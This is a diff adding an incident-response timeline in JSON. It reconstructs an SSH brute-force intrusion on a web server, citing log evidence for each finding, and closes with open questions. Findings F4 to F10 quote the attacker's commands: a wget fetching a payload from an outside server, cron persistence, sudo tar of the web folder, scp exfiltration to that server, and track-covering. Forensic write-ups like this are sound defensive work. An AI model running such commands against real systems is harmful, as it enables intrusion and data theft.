@@ -1,0 +1,114 @@
+{
+  "summary": "An outside address guessed the password of the 'deploy' account over SSH, logged in, ran a downloaded program, made it start every 5 minutes with cron, used sudo to pack the website folder into an archive, copied the archive to an outside server and deleted it. All times are UTC. The logs on web01 are written in Asia/Dubai time (UTC+4), so the same moment appears as 9 Dec 01:xx in auth.log and syslog.",
+  "findings": [
+    {
+      "id": "F1",
+      "time": "2026-12-08T21:02:05Z",
+      "claim": "Password guessing against SSH begins from 203.0.113.45: 42 failed logins in about 7 minutes, for root, deploy and four account names that do not exist.",
+      "evidence": [
+        {"ref": "var/log/auth.log:101", "contains": "Failed password for root from 203.0.113.45"},
+        {"ref": "var/log/auth.log:163", "contains": "from 203.0.113.45"}
+      ]
+    },
+    {
+      "id": "F2",
+      "time": "2026-12-08T21:09:52Z",
+      "claim": "The same address logs in as 'deploy' with a password, 45 seconds after its last failure. The login record agrees.",
+      "evidence": [
+        {"ref": "var/log/auth.log:164", "contains": "Accepted password for deploy from 203.0.113.45"},
+        {"ref": "var/log/wtmp:3", "contains": "user=deploy host=203.0.113.45"}
+      ]
+    },
+    {
+      "id": "F3",
+      "time": "2026-12-08T21:10:30Z",
+      "claim": "The intruder checks who they are, the system, and their sudo rights.",
+      "evidence": [
+        {"ref": "home/deploy/.bash_history:2", "contains": "id"},
+        {"ref": "home/deploy/.bash_history:4", "contains": "uname -a"},
+        {"ref": "home/deploy/.bash_history:6", "contains": "sudo -l"}
+      ]
+    },
+    {
+      "id": "F4",
+      "time": "2026-12-08T21:12:10Z",
+      "claim": "A file is downloaded from 198.51.100.7 to /tmp/.x. The filesystem shows /tmp/.x created one second later and owned by deploy (uid 1001).",
+      "evidence": [
+        {"ref": "home/deploy/.bash_history:8", "contains": "wget -q http://198.51.100.7/x.sh -O /tmp/.x"},
+        {"ref": "fs/body.txt:3", "contains": "/tmp/.x|262150"}
+      ]
+    },
+    {
+      "id": "F5",
+      "time": "2026-12-08T21:12:25Z",
+      "claim": "/tmp/.x is made executable (its ctime changes at 21:12:20) and then run (its atime is 21:12:25).",
+      "evidence": [
+        {"ref": "home/deploy/.bash_history:10", "contains": "chmod +x /tmp/.x"},
+        {"ref": "home/deploy/.bash_history:12", "contains": "/tmp/.x"},
+        {"ref": "fs/body.txt:3", "contains": "|1796764345|"}
+      ]
+    },
+    {
+      "id": "F6",
+      "time": "2026-12-08T21:14:00Z",
+      "claim": "Persistence: a cron job is added for deploy to run /tmp/.x every 5 minutes. The crontab file is created at the same second.",
+      "evidence": [
+        {"ref": "home/deploy/.bash_history:14", "contains": "crontab -"},
+        {"ref": "fs/body.txt:4", "contains": "/var/spool/cron/crontabs/deploy"}
+      ]
+    },
+    {
+      "id": "F7",
+      "time": "2026-12-08T21:15:01Z",
+      "claim": "The cron job starts firing and keeps running every 5 minutes until the end of the log (22:55:01Z), long after the intruder logged out.",
+      "evidence": [
+        {"ref": "var/log/syslog:47", "contains": "(deploy) CMD (/tmp/.x"},
+        {"ref": "var/log/syslog:68", "contains": "(deploy) CMD (/tmp/.x"}
+      ]
+    },
+    {
+      "id": "F8",
+      "time": "2026-12-08T21:20:00Z",
+      "claim": "Using sudo as root, the website folder /var/www is packed into /tmp/.w.tgz. The website files show read access (atime) one second later, which fits tar reading them.",
+      "evidence": [
+        {"ref": "home/deploy/.bash_history:16", "contains": "sudo tar czf /tmp/.w.tgz /var/www"},
+        {"ref": "var/log/auth.log:166", "contains": "COMMAND=/usr/bin/tar czf /tmp/.w.tgz /var/www"},
+        {"ref": "fs/body.txt:2", "contains": "/var/www/html/config.php"}
+      ]
+    },
+    {
+      "id": "F9",
+      "time": "2026-12-08T21:23:40Z",
+      "claim": "The archive is copied to 198.51.100.7 with scp, the same server the payload came from. The archive's atime (21:23:41) fits scp reading it.",
+      "evidence": [
+        {"ref": "home/deploy/.bash_history:18", "contains": "scp /tmp/.w.tgz backup@198.51.100.7:/drop/"},
+        {"ref": "fs/body.txt:5", "contains": "/tmp/.w.tgz (deleted)"}
+      ]
+    },
+    {
+      "id": "F10",
+      "time": "2026-12-08T21:26:02Z",
+      "claim": "Covering tracks: the archive is deleted and 'history -c' is run. History survived because the server writes each command to disk as it runs (PROMPT_COMMAND='history -a'); 'history -c' only clears the shell's memory.",
+      "evidence": [
+        {"ref": "home/deploy/.bash_history:20", "contains": "rm -f /tmp/.w.tgz"},
+        {"ref": "home/deploy/.bash_history:22", "contains": "history -c"},
+        {"ref": "fs/body.txt:5", "contains": "|1796765162|"}
+      ]
+    },
+    {
+      "id": "F11",
+      "time": "2026-12-08T21:27:04Z",
+      "claim": "The SSH session ends.",
+      "evidence": [
+        {"ref": "var/log/auth.log:167", "contains": "session closed for user deploy"},
+        {"ref": "var/log/wtmp:4", "contains": "DEAD_PROCESS"}
+      ]
+    }
+  ],
+  "open_questions": [
+    "What does /tmp/.x do? It was run 21 times by cron. The file itself (inode 262150) should be collected and analysed offline.",
+    "What was in the website folder? config.php normally holds database credentials, which should be treated as stolen and changed.",
+    "How was the deploy password guessed in 42 tries? Check whether the password was weak or reused, and whether password login over SSH should be turned off.",
+    "Did 198.51.100.7 connect again later? Firewall or flow logs are not part of this case."
+  ]
+}
